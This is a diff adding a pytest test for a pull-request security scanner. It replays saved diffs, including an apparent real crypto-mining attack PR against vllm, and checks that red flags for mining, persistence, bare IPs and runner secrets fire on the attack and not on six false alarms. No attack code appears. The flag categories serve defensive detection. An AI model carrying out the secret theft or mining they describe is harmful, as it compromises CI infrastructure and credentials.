+# Replay against real saved attack & false-alarm diffs (when present locally)
+# ---------------------------------------------------------------------------
+
+
+_SAVED_DIFFS_DIR = Path.home() / "Documents" / "fleet-tools" / "tests" / "cases" / "workflow-prs" / "diffs"
+
+
+@pytest.mark.skipif(not _SAVED_DIFFS_DIR.is_dir(), reason="local saved replay diffs not present")
+def test_replay_saved_real_attacks_and_false_alarms() -> None:
+    # Real attack vllm#69944 (SRBMiner + bare IP + persistence + docker.sock) must hit hard red flags.
+    attack_69944 = (_SAVED_DIFFS_DIR / "vllm-69944.diff").read_text(errors="replace")
+    flags_69944 = set(scan_red_flags(attack_69944))
+    assert {"mining", "persistence", "public_bare_ip", "runner_secrets"} <= flags_69944
+
+    # Saved historical false alarms must trigger ZERO hard red flags.
+    for filename in (
+        "vllm-51312.diff",
+        "vllm-54355.diff",
+        "vllm-67826.diff",
+        "vllm-69544.diff",
+        "vllm-69546.diff",
+        "vllm-70077.diff",
+    ):
+        diff_text = (_SAVED_DIFFS_DIR / filename).read_text(errors="replace")
+        assert scan_red_flags(diff_text) == (), f"unexpected red flag on {filename}"
+
+    # Empty diff vllm#67826 resolves immediately to BENIGN without calling Opus 5.5.
+    empty_67826 = (_SAVED_DIFFS_DIR / "vllm-67826.diff").read_text(errors="replace")
+    judge = FakeJudge([])
+    verdict, _ = verify_pr_head(
+        _pr(number=67826), diff_text=empty_67826, red_flags=(), github=FakeGitHub(), judge=judge
+    )
+    assert verdict is PRSecurityVerdict.BENIGN
+    assert not judge.calls
